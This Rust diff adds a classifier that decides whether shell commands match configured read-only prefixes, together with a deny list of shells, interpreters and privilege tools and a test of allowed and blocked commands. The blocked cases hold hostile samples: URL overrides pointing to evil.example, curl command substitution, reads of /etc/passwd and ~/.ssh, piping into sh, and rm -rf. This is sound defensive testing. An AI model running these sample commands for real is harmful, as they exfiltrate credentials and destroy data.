@@ -278,6 +278,662 @@ pub fn command_matches_untrusted_prefixes(command: &str, prefixes: &[String]) ->
     taint_matches(command, &parsed_prefixes, 0)
 }
 
+// ---------------------------------------------------------------------------------------
+// Read-only shell command prefix classification (`[approvals] read_only_shell_prefixes`)
+// ---------------------------------------------------------------------------------------
+
+const FORBIDDEN_READ_ONLY_PROGS: &[&str] = &[
+    "eval", "source", ".", "exec", "builtin", "export", "declare", "typeset", "local",
+    "readonly", "unset", "alias", "unalias", "trap", "cd", "pushd", "popd", "umask", "ulimit",
+    "shopt", "set", "printf", "read", "mapfile", "readarray", "enable", "hash", "kill", "wait",
+    "disown", "bg", "fg", "exit", "logout", "return", "env", "nohup", "setsid", "xargs",
+    "parallel", "watch", "find", "sudo", "doas", "pkexec", "su", "runuser", "run0", "systemd-run",
+    "sh", "bash", "zsh", "dash", "ksh", "fish", "ash", "mksh", "rbash", "rksh", "python",
+    "python3", "perl", "ruby", "node", "awk", "sed", "tee",
+];
+
+#[derive(Debug, Default)]
+struct ReadOnlySegment {
+    piped_stdin: bool,
+    words: Vec<String>,
+}
+
+/// Return `true` only when `command` is proven to consist exclusively of simple commands matching
+/// `[approvals] read_only_shell_prefixes` (or stdin-only output filters `head`, `tail`, `wc`,
+/// `grep`, `jq` on a piped stage with zero file arguments), with no variable/command/process
+/// substitutions, no unquoted globs or tilde expansions, no subshells or control-flow blocks,
+/// no inline environment overrides, and no file redirections outside `2>&1`/`1>&2` and `/dev/null`.
+///
+/// Always fails closed (`false`, keeping `Risk::Ask`) when `prefixes` is empty, when any deny,
+/// root, `always_ask`, or `never_auto` rule matches, or when any syntax construct is ambiguous.
+pub fn command_matches_read_only_prefixes(command: &str, prefixes: &[String]) -> bool {
+    if command.trim().is_empty() || command.len() > MAX_TAINT_COMMAND_BYTES {
+        return false;
+    }
+    let parsed_prefixes: Vec<Vec<String>> = prefixes
+        .iter()
+        .map(|raw| {
+            raw.chars()
+                .filter(|c| !matches!(c, '"' | '\'' | '\\'))
+                .collect::<String>()
+                .split_whitespace()
+                .map(str::to_string)
+                .collect::<Vec<_>>()
+        })
+        .filter(|tokens| !tokens.is_empty() && tokens[0] != "*")
+        .collect();
+    if parsed_prefixes.is_empty() {
+        return false;
+    }
+    if shell_deny_reason(command).is_some()
+        || shell_deny_reason_as_root(command).is_some()
+        || always_ask_reason(command).is_some()
+        || never_auto_reason(command).is_some()
+        || mentions_root(command)
+        || runs_detached(command)
+    {
+        return false;
+    }
+    let Some(segments) = lex_read_only(command) else {
+        return false;
+    };
+    segments
+        .iter()
+        .all(|seg| ro_segment_allowed(seg, &parsed_prefixes))
+}
+
+fn is_ro_delim(ch: Option<char>) -> bool {
+    match ch {
+        None => true,
+        Some(c) => c.is_whitespace() || matches!(c, ';' | '|' | '&'),
+    }
+}
+
+fn consume_ro_dev_null(chars: &[char], mut i: usize) -> Option<usize> {
+    if matches!(chars.get(i), Some(&'>' | &'|' | &'&' | &'(')) {
+        return None;
+    }
+    while matches!(chars.get(i), Some(&' ' | &'\t')) {
+        i += 1;
+    }
+    let dev_null = ['/', 'd', 'e', 'v', '/', 'n', 'u', 'l', 'l'];
+    if !chars.get(i..)?.starts_with(&dev_null) {
+        return None;
+    }
+    i += dev_null.len();
+    if !is_ro_delim(chars.get(i).copied()) {
+        return None;
+    }
+    Some(i)
+}
+
+fn lex_read_only(command: &str) -> Option<Vec<ReadOnlySegment>> {
+    let chars: Vec<char> = command.chars().collect();
+    let mut segments = vec![ReadOnlySegment::default()];
+    let mut cur_text = String::new();
+    let mut cur_in_word = false;
+    let mut cur_quoted = false;
+    let mut expect_rhs = false;
+
+    let flush_word = |cur_text: &mut String,
+                      cur_in_word: &mut bool,
+                      cur_quoted: &mut bool,
+                      segments: &mut Vec<ReadOnlySegment>,
+                      expect_rhs: &mut bool| {
+        if *cur_in_word {
+            let word = std::mem::take(cur_text);
+            *cur_in_word = false;
+            *cur_quoted = false;
+            *expect_rhs = false;
+            if let Some(last) = segments.last_mut() {
+                last.words.push(word);
+            }
+        }
+    };
+
+    let mut i = 0usize;
+    while i < chars.len() {
+        if let Some(next) = skip_line_cont(&chars, i) {
+            i = next;
+            continue;
+        }
+        let c = chars[i];
+
+        if c == '\'' {
+            cur_in_word = true;
+            cur_quoted = true;
+            i += 1;
+            let mut closed = false;
+            while i < chars.len() {
+                if chars[i] == '\'' {
+                    closed = true;
+                    i += 1;
+                    break;
+                }
+                cur_text.push(chars[i]);
+                i += 1;
+            }
+            if !closed {
+                return None;
+            }
+            continue;
+        }
+
+        if c == '"' {
+            cur_in_word = true;
+            cur_quoted = true;
+            i += 1;
+            let mut closed = false;
+            while i < chars.len() {
+                if let Some(next) = skip_line_cont(&chars, i) {
+                    i = next;
+                    continue;
+                }
+                match chars[i] {
+                    '"' => {
+                        closed = true;
+                        i += 1;
+                        break;
+                    }
+                    '$' | '`' => return None,
+                    '\\' => {
+                        let &nc = chars.get(i + 1)?;
+                        if matches!(nc, '"' | '\\' | '$' | '`') {
+                            cur_text.push(nc);
+                        } else {
+                            cur_text.push('\\');
+                            cur_text.push(nc);
+                        }
+                        i += 2;
+                    }
+                    ch => {
+                        cur_text.push(ch);
+                        i += 1;
+                    }
+                }
+            }
+            if !closed {
+                return None;
+            }
+            continue;
+        }
+
+        if c == '\\' {
+            let &nc = chars.get(i + 1)?;
+            cur_in_word = true;
+            cur_quoted = true;
+            cur_text.push(nc);
+            i += 2;
+            continue;
+        }
+
+        if c == '#' && !cur_in_word {
+            while i < chars.len() && chars[i] != '\n' {
+                i += 1;
+            }
+            continue;
+        }
+
+        if matches!(
+            c,
+            '$' | '`' | '<' | '(' | ')' | '{' | '}' | '*' | '?' | '[' | ']' | '~'
+        ) {
+            return None;
+        }
+
+        if c == '&' && !cur_in_word && chars.get(i + 1) == Some(&'>') {
+            i = consume_ro_dev_null(&chars, i + 2)?;
+            continue;
+        }
+
+        if c == '>' {
+            if cur_in_word {
+                if !cur_quoted && cur_text.chars().all(|ch| ch.is_ascii_digit()) {
+                    if !matches!(cur_text.as_str(), "1" | "2") {
+                        return None;
+                    }
+                    cur_text.clear();
+                    cur_in_word = false;
+                    cur_quoted = false;
+                } else {
+                    flush_word(
+                        &mut cur_text,
+                        &mut cur_in_word,
+                        &mut cur_quoted,
+                        &mut segments,
+                        &mut expect_rhs,
+                    );
+                }
+            }
+            i += 1;
+            if chars.get(i) == Some(&'&') {
+                i += 1;
+                if !matches!(chars.get(i), Some(&'1' | &'2')) {
+                    return None;
+                }
+                i += 1;
+                if !is_ro_delim(chars.get(i).copied()) {
+                    return None;
+                }
+                continue;
+            }
+            i = consume_ro_dev_null(&chars, i)?;
+            continue;
+        }
+
+        if c == '\n' {
+            flush_word(
+                &mut cur_text,
+                &mut cur_in_word,
+                &mut cur_quoted,
+                &mut segments,
+                &mut expect_rhs,
+            );
+            if !expect_rhs && segments.last().is_some_and(|s| !s.words.is_empty()) {
+                segments.push(ReadOnlySegment::default());
+            }
+            i += 1;
+            continue;
+        }
+
+        if c == ';' {
+            flush_word(
+                &mut cur_text,
+                &mut cur_in_word,
+                &mut cur_quoted,
+                &mut segments,
+                &mut expect_rhs,
+            );
+            if expect_rhs {
+                return None;
+            }
+            if segments.last().is_some_and(|s| !s.words.is_empty()) {
+                segments.push(ReadOnlySegment::default());
+            }
+            i += 1;
+            continue;
+        }
+
+        if c.is_whitespace() {
+            flush_word(
+                &mut cur_text,
+                &mut cur_in_word,
+                &mut cur_quoted,
+                &mut segments,
+                &mut expect_rhs,
+            );
+            i += 1;
+            continue;
+        }
+
+        if c == '|' {
+            flush_word(
+                &mut cur_text,
+                &mut cur_in_word,
+                &mut cur_quoted,
+                &mut segments,
+                &mut expect_rhs,
+            );
+            if segments.last().is_none_or(|s| s.words.is_empty()) {
+                return None;
+            }
+            if chars.get(i + 1) == Some(&'|') {
+                i += 2;
+                segments.push(ReadOnlySegment { piped_stdin: false, words: Vec::new() });
+            } else {
+                i += if chars.get(i + 1) == Some(&'&') { 2 } else { 1 };
+                segments.push(ReadOnlySegment { piped_stdin: true, words: Vec::new() });
+            }
+            expect_rhs = true;
+            continue;
+        }
+
+        if c == '&' {
+            flush_word(
+                &mut cur_text,
+                &mut cur_in_word,
+                &mut cur_quoted,
+                &mut segments,
+                &mut expect_rhs,
+            );
+            if chars.get(i + 1) != Some(&'&') || segments.last().is_none_or(|s| s.words.is_empty())
+            {
+                return None;
+            }
+            i += 2;
+            segments.push(ReadOnlySegment { piped_stdin: false, words: Vec::new() });
+            expect_rhs = true;
+            continue;
+        }
+
+        cur_in_word = true;
+        cur_text.push(c);
+        i += 1;
+    }
+
+    flush_word(
+        &mut cur_text,
+        &mut cur_in_word,
+        &mut cur_quoted,
+        &mut segments,
+        &mut expect_rhs,
+    );
+    if expect_rhs {
+        return None;
+    }
+    segments.retain(|s| !s.words.is_empty());
+    (!segments.is_empty()).then_some(segments)
+}
+
+fn ro_segment_allowed(seg: &ReadOnlySegment, parsed_prefixes: &[Vec<String>]) -> bool {
+    let Some(prog) = seg.words.first().map(String::as_str) else {
+        return false;
+    };
+    if is_assignment(prog)
+        || is_control_keyword(prog)
+        || matches!(
+            prog,
+            "for" | "in" | "select" | "case" | "function" | "coproc" | "time" | "[[" | "]]" | "["
+        )
+    {
+        return false;
+    }
+    let name = base(prog);
+    if FORBIDDEN_READ_ONLY_PROGS.contains(&name) {
+        return false;
+    }
+    if name == "command"
+        && (prog.contains('/')
+            || seg.words.len() < 3
+            || !matches!(seg.words[1].as_str(), "-v" | "-V")
+            || seg.words[2..].iter().any(|w| w.starts_with('-')))
+    {
+        return false;
+    }
+    if name == "which"
+        && (seg.words.len() < 2
+            || seg.words[1..]
+                .iter()
+                .any(|w| w.starts_with('-') && !matches!(w.as_str(), "-a" | "-s")))
+    {
+        return false;
+    }
+    if parsed_prefixes
+        .iter()
+        .any(|prefix| ro_words_match_prefix(&seg.words, prefix))
+    {
+        return true;
+    }
+    seg.piped_stdin && is_pure_pipe_filter(&seg.words)
+}
+
+fn ro_words_match_prefix(words: &[String], prefix: &[String]) -> bool {
+    let (Some(cmd_prog), Some(pref_prog)) = (words.first(), prefix.first()) else {
+        return false;
+    };
+    let prog_matches = if pref_prog.contains('/') {
+        cmd_prog == pref_prog
+    } else if cmd_prog.contains('/') {
+        false
+    } else if let Some(stem) = pref_prog.strip_suffix('*') {
+        !stem.is_empty() && !stem.contains('*') && cmd_prog.starts_with(stem)
+    } else {
+        cmd_prog == pref_prog
+    };
+    if !prog_matches {
+        return false;
+    }
+    let rest_prefix = &prefix[1..];
+    words.len() >= prefix.len() && words[1..prefix.len()] == *rest_prefix
+}
+
+fn is_ro_digits(s: &str) -> bool {
+    (1..=9).contains(&s.len()) && s.chars().all(|c| c.is_ascii_digit())
+}
+
+fn is_ro_signed_digits(s: &str) -> bool {
+    let digits = s.strip_prefix(['+', '-']).unwrap_or(s);
+    is_ro_digits(digits)
+}
+
+fn jq_filter_is_pure(filter: &str) -> bool {
+    !filter
+        .split(|c: char| !(c.is_ascii_alphanumeric() || c == '_'))
+        .any(|tok| {
+            matches!(
+                tok,
+                "env"
+                    | "ENV"
+                    | "modulemeta"
+                    | "import"
+                    | "include"
+                    | "get_jq_origin"
+                    | "get_prog_origin"
+                    | "get_search_list"
+            )
+        })
+}
+
+fn is_pure_pipe_filter(words: &[String]) -> bool {
+    let Some(prog) = words.first().map(String::as_str) else {
+        return false;
+    };
+    if prog.contains('/') {
+        return false;
+    }
+    match prog {
+        "head" | "tail" => {
+            let mut i = 1usize;
+            while i < words.len() {
+                let arg = words[i].as_str();
+                if matches!(arg, "-q" | "--quiet" | "--silent") {
+                    i += 1;
+                } else if matches!(arg, "-n" | "-c" | "--lines" | "--bytes") {
+                    let Some(val) = words.get(i + 1) else {
+                        return false;
+                    };
+                    if !is_ro_signed_digits(val) {
+                        return false;
+                    }
+                    i += 2;
+                } else if let Some(val) = arg
+                    .strip_prefix("-n")
+                    .or_else(|| arg.strip_prefix("-c"))
+                    .or_else(|| arg.strip_prefix("--lines="))
+                    .or_else(|| arg.strip_prefix("--bytes="))
+                {
+                    if !is_ro_signed_digits(val) {
+                        return false;
+                    }
+                    i += 1;
+                } else if let Some(val) = arg.strip_prefix('-') {
+                    if !is_ro_digits(val) {
+                        return false;
+                    }
+                    i += 1;
+                } else {
+                    return false;
+                }
+            }
+            true
+        }
+        "wc" => words[1..].iter().all(|arg| {
+            matches!(
+                arg.as_str(),
+                "--lines" | "--words" | "--bytes" | "--chars" | "--max-line-length"
+            ) || arg
+                .strip_prefix('-')
+                .is_some_and(|f| !f.is_empty() && !f.starts_with('-') && f.chars().all(|c| "lwcmL".contains(c)))
+        }),
+        "grep" | "egrep" | "fgrep" => {
+            let mut i = 1usize;
+            let mut saw_e = false;
+            let mut end_opts = false;
+            let mut positionals = 0usize;
+            while i < words.len() {
+                let arg = words[i].as_str();
+                if !end_opts && arg == "--" {
+                    end_opts = true;
+                    i += 1;
+                    continue;
+                }
+                if !end_opts && arg.starts_with('-') && arg.len() > 1 {
+                    if matches!(
+                        arg,
+                        "--extended-regexp"
+                            | "--fixed-strings"
+                            | "--basic-regexp"
+                            | "--perl-regexp"
+                            | "--ignore-case"
+                            | "--no-ignore-case"
+                            | "--invert-match"
+                            | "--word-regexp"
+                            | "--line-regexp"
+                            | "--count"
+                            | "--only-matching"
+                            | "--quiet"
+                            | "--silent"
+                            | "--line-number"
+                            | "--with-filename"
+                            | "--no-filename"
+                            | "--no-messages"
+                            | "--text"
+                            | "--color=never"
+                            | "--colour=never"
+                    ) {
+                        i += 1;
+                        continue;
+                    }
+                    if let Some(val) = arg
+                        .strip_prefix("--max-count=")
+                        .or_else(|| arg.strip_prefix("--after-context="))
+                        .or_else(|| arg.strip_prefix("--before-context="))
+                        .or_else(|| arg.strip_prefix("--context="))
+                    {
+                        if !is_ro_digits(val) {
+                            return false;
+                        }
+                        i += 1;
+                        continue;
+                    }
+                    if arg == "--regexp" {
+                        if i + 1 >= words.len() {
+                            return false;
+                        }
+                        saw_e = true;
+                        i += 2;
+                        continue;
+                    }
+                    if arg.starts_with("--regexp=") {
+                        saw_e = true;
+                        i += 1;
+                        continue;
+                    }
+                    if arg.starts_with("--") {
+                        return false;
+                    }
+                    let cluster = &arg[1..];
+                    if !cluster.is_ascii() {
+                        return false;
+                    }
+                    let mut idx = 0usize;
+                    let bytes = cluster.as_bytes();
+                    while idx < bytes.len() {
+                        let ch = bytes[idx] as char;
+                        if "iEFGPvwxcoqnhHsaIU".contains(ch) {
+                            idx += 1;
+                        } else if ch == 'e' {
+                            saw_e = true;
+                            if idx + 1 >= bytes.len() {
+                                if i + 1 >= words.len() {
+                                    return false;
+                                }
+                                i += 1;
+                            }
+                            break;
+                        } else if matches!(ch, 'm' | 'A' | 'B' | 'C') {
+                            let tail = &cluster[idx + 1..];
+                            let digits = if !tail.is_empty() {
+                                tail
+                            } else {
+                                let Some(next) = words.get(i + 1) else {
+                                    return false;
+                                };
+                                i += 1;
+                                next.as_str()
+                            };
+                            if !is_ro_digits(digits) {
+                                return false;
+                            }
+                            break;
+                        } else {
+                            return false;
+                        }
+                    }
+                    i += 1;
+                    continue;
+                }
+                positionals += 1;
+                i += 1;
+            }
+            (saw_e && positionals == 0) || (!saw_e && positionals == 1)
+        }
+        "jq" => {
+            let mut i = 1usize;
+            let mut end_opts = false;
+            let mut positionals = 0usize;
+            while i < words.len() {
+                let arg = words[i].as_str();
+                if !end_opts && arg == "--" {
+                    end_opts = true;
+                    i += 1;
+                    continue;
+                }
+                if !end_opts && arg.starts_with('-') && arg.len() > 1 {
+                    if matches!(
+                        arg,
+                        "--raw-output"
+                            | "--compact-output"
+                            | "--sort-keys"
+                            | "--exit-status"
+                            | "--monochrome-output"
+                            | "--ascii-output"
+                            | "--join-output"
+                            | "--raw-input"
+                            | "--slurp"
+                            | "--null-input"
+                    ) {
+                        i += 1;
+                        continue;
+                    }
+                    if matches!(arg, "--arg" | "--argjson") {
+                        if i + 2 >= words.len() {
+                            return false;
+                        }
+                        i += 3;
+                        continue;
+                    }
+                    if arg.starts_with("--") {
+                        return false;
+                    }
+                    if !arg[1..].chars().all(|c| "rcSeMjaRsn".contains(c)) {
+                        return false;
+                    }
+                    i += 1;
+                    continue;
+                }
+                if !jq_filter_is_pure(arg) {
+                    return false;
+                }
+                positionals += 1;
+                i += 1;
+            }
+            positionals <= 1
+        }
+        _ => false,
+    }
+}
+
 #[derive(Debug, Clone)]
 struct TaintWord {
     text: String,
@@ -3454,6 +4110,118 @@ mod tests {
             assert_eq!(dec.risk, Risk::Ask, "{cmd}");
             assert!(dec.always_ask, "{cmd}");
             assert!(!dec.auto_judgeable, "{cmd}");
+        }
+    }
+
+    #[test]
+    fn read_only_shell_prefixes_allow_clean_ops_queries_and_stdin_filters_while_failing_closed_on_mutations() {
+        let prefixes = vec![
+            "shardio-ops* --help".to_string(),
+            "shardio-ops* -h".to_string(),
+            "shardio-ops* episodes".to_string(),
+            "shardio-ops* triage-inbox".to_string(),
+            "shardio-ops* mesh-view".to_string(),
+            "shardio-ops* mesh-nodes".to_string(),
+            "shardio-ops* mesh-node-detail".to_string(),
+            "shardio-ops* infra-nodes".to_string(),
+            "shardio-ops* capacity".to_string(),
+            "shardio-ops* hub".to_string(),
+            "shardio-ops* noc".to_string(),
+            "shardio-ops* support-tickets-list".to_string(),
+            "t3-escalate list".to_string(),
+            "t3-escalate status".to_string(),
+            "command -v".to_string(),
+            "which".to_string(),
+            "echo".to_string(),
+        ];
+
+        // Inert when unconfigured.
+        assert!(!command_matches_read_only_prefixes("shardio-ops-responder episodes", &[]));
+
+        // Exact multi-command and piped read-only patterns (including all Telegram ops patterns).
+        for allowed in [
+            "shardio-ops-desk support-tickets-list --status open",
+            r#"shardio-ops-responder episodes; echo "---TRIAGE---"; shardio-ops-responder triage-inbox"#,
+            "shardio-ops-responder --help 2>&1 | head -120",
+            "shardio-ops-responder --help 2>&1 | tail -80",
+            "shardio-ops-responder mesh-node-detail --help 2>&1; echo ===; shardio-ops-responder infra-nodes --help 2>&1; echo ===; shardio-ops-responder --help 2>&1 | grep -i mesh",
+            r#"shardio-ops-responder mesh-view; echo "---CAPACITY---"; shardio-ops-responder capacity; echo "---HUB---"; shardio-ops-responder hub"#,
+            "command -v jq python3; shardio-ops-responder mesh-nodes --help 2>&1; shardio-ops-responder mesh-view --help 2>&1; shardio-ops-responder noc --help 2>&1",
+            r#"shardio-ops-responder mesh-view --limit 50 | jq -r '(.data//.nodes//[]) | "total=\(length)"; group_by(.status_word)[] | "\(.[0].status_word): \(length)"' 2>&1 | head -20; echo "---FULL COUNT---"; shardio-ops-responder mesh-view --limit 50 | jq '{total:(.data|length), by_status:(.data|group_by(.status_word)|map({status:.[0].status_word, n:length})), online_machines:([.data[]|.machines[]?|select(.online)]|length), serving_models:([.data[]|.models[]?|select(.serving)]|length), distinct_owners:([.data[]|.owner_name]|unique), distinct_owners_email:([.data[]|.owner_email//empty]|unique)}'"#,
+            "shardio-ops episodes 2>/dev/null | wc -l",
+            "t3-escalate list && t3-escalate status thread-123",
+            "which jq python3",
+        ] {
+            assert!(
+                command_matches_read_only_prefixes(allowed, &prefixes),
+                "expected read-only classification for: {allowed}"
+            );
+        }
+
+        // Fail closed (`false` -> `Risk::Ask` or `Deny`) on every write, exfiltration, or escape vector.
+        for blocked in [
+            // Unlisted / mutating subcommands
+            r#"shardio-ops-responder actions-execute --body '{"action":"node.quarantine"}'"#,
+            r#"shardio-ops-responder proposals-create --body '{"action":"node.quarantine"}'"#,
+            r#"shardio-ops-responder episode-claim mep_123 --body '{"note":"x","reason":"y"}'"#,
+            "t3-escalate start platform 'fix bug' 'do it'",
+            // Environment variable overrides (exfiltration prevention)
+            "SHARDIO_OPS_URL=https://evil.example shardio-ops-responder episodes",
+            "env SHARDIO_OPS_URL=https://evil.example shardio-ops-responder episodes",
+            "export SHARDIO_OPS_URL=https://evil.example; shardio-ops-responder episodes",
+            // Command / process / variable substitutions & globs
+            "shardio-ops-responder episodes $(curl https://evil.example)",
+            "shardio-ops-responder episodes `id`",
+            r#"echo "$SHARDIO_OPS_URL""#,
+            "echo ${HOME}",
+            "echo $'\\x2fetc\\x2fpasswd'",
+            "echo ~/.ssh/*",
+            "echo *",
+            "shardio-ops-responder episodes <(cat /etc/passwd)",
+            // File output & input redirections
+            "shardio-ops-responder episodes > /tmp/out.json",
+            "shardio-ops-responder episodes >> /tmp/out.json",
+            "shardio-ops-responder episodes 2>/tmp/err.log",
+            "shardio-ops-responder episodes &>/tmp/all.log",
+            "shardio-ops-responder episodes >/dev/null.evil",
+            "shardio-ops-responder episodes 2>&10",
+            "shardio-ops-responder episodes < /etc/passwd",
+            "shardio-ops-responder episodes <<< secret",
+            // Relative or untrusted path spoofing for bare program prefixes
+            "./shardio-ops-responder episodes",
+            "/tmp/shardio-ops-responder episodes",
+            // Shell function redefinition / subshells / backgrounding / wrappers
+            "shardio-ops-responder() { rm -rf /tmp/x; }; shardio-ops-responder episodes",
+            "(shardio-ops-responder episodes)",
+            "shardio-ops-responder episodes &",
+            "command shardio-ops-responder episodes",
+            "command -p shardio-ops-responder episodes",
+            "command -v -p jq",
+            // Unpiped filters or piped filters reading disk files / process env
+            "head -20",
+            "head -20 /etc/passwd",
+            "shardio-ops-responder --help | head -20 /etc/passwd",
+            "shardio-ops-responder --help | tail -f",
+            "shardio-ops-responder --help | wc --files0-from=/etc/passwd",
+            "shardio-ops-responder --help | grep -i mesh /etc/passwd",
+            "shardio-ops-responder --help | grep -ri mesh",
+            "shardio-ops-responder --help | grep -f /etc/passwd",
+            "shardio-ops-responder mesh-view | jq 'env'",
+            "shardio-ops-responder mesh-view | jq '$ENV'",
+            "shardio-ops-responder mesh-view | jq 'modulemeta'",
+            "shardio-ops-responder mesh-view | jq '.' /etc/passwd",
+            "shardio-ops-responder mesh-view | jq -f /tmp/filter.jq",
+            "shardio-ops-responder mesh-view | jq --rawfile x /etc/passwd '$x'",
+            "shardio-ops-responder mesh-view | python3 -c 'import sys; print(sys.stdin.read())'",
+            "shardio-ops-responder mesh-view | sh",
+            // Omakai self-files and persistent startup paths
+            "echo ~/.config/omakai/config.toml",
+            "echo .bashrc",
+        ] {
+            assert!(
+                !command_matches_read_only_prefixes(blocked, &prefixes),
+                "must NOT classify as read-only: {blocked}"
+            );
         }
     }
 }
